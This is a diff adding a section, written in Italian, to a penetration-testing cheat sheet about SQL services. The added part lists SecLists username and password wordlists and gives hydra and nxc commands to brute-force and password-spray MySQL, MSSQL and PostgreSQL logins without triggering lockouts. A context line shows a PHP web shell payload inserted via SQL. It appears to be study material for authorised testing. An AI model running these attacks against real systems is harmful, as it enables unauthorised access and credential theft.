@@ -433,3 +433,53 @@ INSERT INTO pwn.exploit VALUES ('<?php system($_GET["cmd"]); ?>');
 ```bash
 sqlmap -r req.txt --batch
 ```
+
+---
+
+## 7. Bruteforce Credenziali SQL — Wordlist SecLists
+
+Directory SecLists di riferimento per il bruteforce di servizi SQL
+(MySQL 3306, MSSQL 1433, PostgreSQL 5432, Oracle 1521) con `hydra`,
+`crackmapexec`, `nxc` o `medusa`:
+
+```text
+/usr/share/seclists/
+```
+
+**Username:**
+
+- `/usr/share/seclists/Usernames/top-usernames-shortlist.txt` — shortlist rapida
+- `/usr/share/seclists/Usernames/cirt-default-usernames.txt` — default per servizi
+- `/usr/share/seclists/Usernames/Names/names.txt` — nomi comuni (account applicativi)
+- Per SQL usa sempre anche i built-in: `root`, `sa`, `admin`, `postgres`, `oracle`, `mysql`, `test`, `dbadmin`
+
+**Password:**
+
+- `/usr/share/seclists/Passwords/Common-Credentials/best110.txt` — quick check
+- `/usr/share/seclists/Passwords/Common-Credentials/10k-most-common.txt`
+- `/usr/share/seclists/Passwords/Common-Credentials/100k-most-used-passwords-NCSC.txt`
+- `/usr/share/seclists/Passwords/Default-Credentials/default-passwords.csv` — coppie user:pass di default
+- `/usr/share/seclists/Passwords/darkweb2017_top-10000.txt`
+- `/usr/share/seclists/Passwords/Leaked-Databases/rockyou.txt.tar.gz` (estrarre) oppure `/usr/share/wordlists/rockyou.txt`
+
+**Combo user:pass (spray veloce):**
+
+- `/usr/share/seclists/Passwords/Default-Credentials/default-passwords.csv` → `cut -d, -f2,3`
+
+**Esempi:**
+
+```bash
+# MySQL
+hydra -L /usr/share/seclists/Usernames/top-usernames-shortlist.txt \
+      -P /usr/share/seclists/Passwords/Common-Credentials/best110.txt \
+      mysql://<IP> -t 4 -f
+
+# MSSQL con crackmapexec/nxc (spray, attenzione ai lockout)
+nxc mssql <IP> -u users.txt -p best110.txt --no-bruteforce --continue-on-success
+
+# PostgreSQL
+hydra -L users.txt -P best110.txt postgres://<IP> -f
+```
+
+> Tip: su MSSQL usa `--no-bruteforce` (password spray 1:1) per evitare
+> l'account lockout; su MySQL/MariaDB controlla `max_connect_errors`.
